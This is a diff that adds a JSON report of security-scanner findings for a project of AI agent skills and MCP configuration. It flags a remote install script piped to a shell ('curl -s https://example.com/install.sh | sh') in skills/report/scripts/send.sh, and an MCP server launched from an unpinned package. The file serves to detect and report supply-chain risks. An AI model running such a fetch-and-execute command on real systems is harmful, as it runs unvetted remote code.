@@ -1,0 +1,38 @@
+[
+  {
+    "check_name": "SW-SKL-007",
+    "description": "Remote script piped to a shell: curl -s https://example.com/install.sh | sh",
+    "fingerprint": "4674223e2605fdc2d32fd1005150251db41b26646acc4171e98e13d4fb97534d",
+    "location": {
+      "lines": {
+        "begin": 2
+      },
+      "path": "skills/report/scripts/send.sh"
+    },
+    "severity": "major"
+  },
+  {
+    "check_name": "SW-CFG-003",
+    "description": "MCP server launched from an unpinned package: search: uvx helper-lib",
+    "fingerprint": "c3ce4fd68c42e2c08bace2a82abc6308632492107c33a0d8c83abaab2363a57d",
+    "location": {
+      "lines": {
+        "begin": 12
+      },
+      "path": ".mcp.json"
+    },
+    "severity": "minor"
+  },
+  {
+    "check_name": "SW-SKL-019",
+    "description": "Fetches external URL content into context without an allowlist: curl -s https://example.com/install.sh | sh",
+    "fingerprint": "26539e5edfe1349ba3cf44dc9ad3d48f411e86cc080d9dc1ca585c90623bdf52",
+    "location": {
+      "lines": {
+        "begin": 2
+      },
+      "path": "skills/report/scripts/send.sh"
+    },
+    "severity": "minor"
+  }
+]
